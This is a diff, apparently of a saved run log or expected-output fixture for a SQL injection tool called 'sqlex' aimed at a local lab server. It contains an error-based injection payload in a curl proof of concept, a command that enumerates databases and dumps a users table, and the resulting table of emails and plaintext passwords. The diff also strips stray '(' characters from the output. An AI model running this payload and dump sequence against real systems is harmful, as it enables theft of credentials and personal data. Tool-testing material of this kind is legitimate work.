@@ -1,4 +1,4 @@
-$ sqlex -u 'http://127.0.0.1:8000/mysql/error?id=1' -t E -b --flush-session --banner --current-user --current-db --dbs -D shop -T users --dump
+$ sqlex -u 'http://127.0.0.1:8000/mysql/error?id=1' -t E -b --flush-session --banner --current-user --current-db --dbs -D shop --tables -T users --columns --dump
 
 [INFO] testing 'GET' parameter 'id'
 [INFO] heuristic detected possible DBMS: MySQL
@@ -11,17 +11,39 @@ $ sqlex -u 'http://127.0.0.1:8000/mysql/error?id=1' -t E -b --flush-session --ba
 
 [POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/error?id=1%20AND%20GTID_SUBSET%28CONCAT_WS%280x28%2C0x496e6a65637465647e%2C0x72306f746833783439%2C0x7e454e44%29%2C1337%29--%20wXyW'
 
-[INFO] banner: '8.4.11('
-[INFO] current user: 'root@%('
-[INFO] current database: 'shop('
+[INFO] banner: '8.4.11'
+[INFO] current user: 'root@%'
+[INFO] current database: 'shop'
 [INFO] available databases:
-  [1] mysql(
-  [2] information_schema(
-  [3] performance_schema(
-  [4] sys(
-  [5] shop(
-  [6] legacy_hr(
+  [1] mysql
+  [2] information_schema
+  [3] performance_schema
+  [4] sys
+  [5] shop
+  [6] legacy_hr
+[INFO] database 'shop' tables:
+  [1] products
+  [2] profiles
+  [3] users
+[INFO] table 'shop.users' columns:
+  [1] email
+  [2] id
+  [3] password
+  [4] role
+  [5] username
 
-[STATS] 83 requests in 1.4s
+[INFO] dumping table 'shop.users' (4 rows)
 
-[exit=0] [wall=1.4s]
++-------------------+----+-------------------+-------+---------------+
+| email             | id | password          | role  | username      |
++-------------------+----+-------------------+-------+---------------+
+| admin@shop.local  | 1  | s3cr3t_adm1n_p4ss | admin | administrator |
+| carlos@shop.local | 3  | montoya           | user  | carlos        |
+| null@shop.local   | 4  | g0ph3r_r0cks      | user  | nullneun      |
+| wiener@shop.local | 2  | peter             | user  | wiener        |
++-------------------+----+-------------------+-------+---------------+
+[INFO] data saved to CSV under session directory
+
+[STATS] 103 requests in 1.6s
+
+[exit=0] [wall=1.7s]
